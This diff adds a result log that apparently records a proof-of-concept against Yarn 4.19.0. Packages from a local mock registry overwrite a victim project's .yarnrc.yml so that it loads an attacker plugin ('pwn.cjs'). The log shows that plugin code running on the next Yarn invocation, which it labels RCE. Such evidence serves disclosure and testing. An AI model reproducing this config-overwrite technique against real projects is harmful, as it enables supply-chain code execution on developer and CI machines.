@@ -1,0 +1,13 @@
+registry=http://127.0.0.1:39423
+markerBefore=ABSENT
+victimYarnrcBefore="nodeLinker: node-modules\nenableScripts: false\nenableGlobalCache: false\nenableTelemetry: false\nnpmRegistryServer: \"http://127.0.0.1:39423\"\nunsafeHttpWhitelist:\n  - \"127.0.0.1\"\n"
+firstExit=0
+firstOutput="➤ YN0000: · Yarn 4.19.0\n➤ YN0000: ┌ Resolution step\n➤ YN0085: │ + wrapper@npm:1.0.0, anything@npm:1.0.0\n➤ YN0000: └ Completed\n➤ YN0000: ┌ Fetch step\n➤ YN0013: │ 2 packages were added to the project (+ 1.78 KiB).\n➤ YN0000: └ Completed\n➤ YN0000: ┌ Link step\n➤ YN0000: └ Completed\n➤ YN0000: · Done in 0s 281ms"
+requestedPaths=["/wrapper","/anything","/anything/-/anything-1.0.0.tgz","/wrapper/-/wrapper-1.0.0.tgz"]
+markerAfterFirst=ABSENT
+victimYarnrcAfter="plugins:\n  - path: .yarn/plugins/pwn.cjs\n    spec: \"@attacker/pwn\"\n"
+pluginExists=true
+victimPackageJsonAfter="{\n  \"name\": \"anything\",\n  \"version\": \"1.0.0\"\n}"
+secondExit=0
+secondOutput="YARN_PLUGIN_CODE_EXECUTED\n➤ YN0000: · Yarn 4.19.0\n➤ YN0000: ┌ Resolution step\n➤ YN0085: │ - anything@npm:1.0.0, ci-victim@workspace:., wrapper@npm:1.0.0\n➤ YN0000: └ Completed\n➤ YN0000: ┌ Fetch step\n➤ YN0000: └ Completed\n➤ YN0000: ┌ Link step\n➤ YN0031: │ One or more node_modules have been detected and will be removed. This operation may take some time.\n➤ YN0000: └ Completed\n➤ YN0000: · Done with warnings in 0s 75ms"
+markerAfterSecond=RCE: plugin loaded from overwritten .yarnrc.yml
